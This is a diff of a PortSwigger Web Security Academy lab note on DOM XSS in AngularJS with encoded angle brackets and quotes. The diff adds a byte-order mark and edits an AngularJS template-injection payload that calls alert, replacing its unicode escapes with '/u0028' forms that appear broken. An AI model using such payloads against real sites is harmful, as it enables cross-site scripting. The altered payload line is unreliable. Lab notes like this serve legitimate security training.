@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   DOM XSS in AngularJS with Encoded Angle Brackets and Quotes notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code
@@ -43,7 +43,7 @@ Payloads tested
 ```
 
 ```
-{{[].pop.constructor&#40'alert\u00281\u0029'&#41&#40&#41}}
+{{[].pop.constructor&#40'alert/u00281/u0029'&#41&#40&#41}}
 ```
 
 <figure><img src="../../.gitbook/assets/{33B844DD-73A1-4A36-B28C-4FA2CD0C6B61}.png" alt=""><figcaption></figcaption></figure>
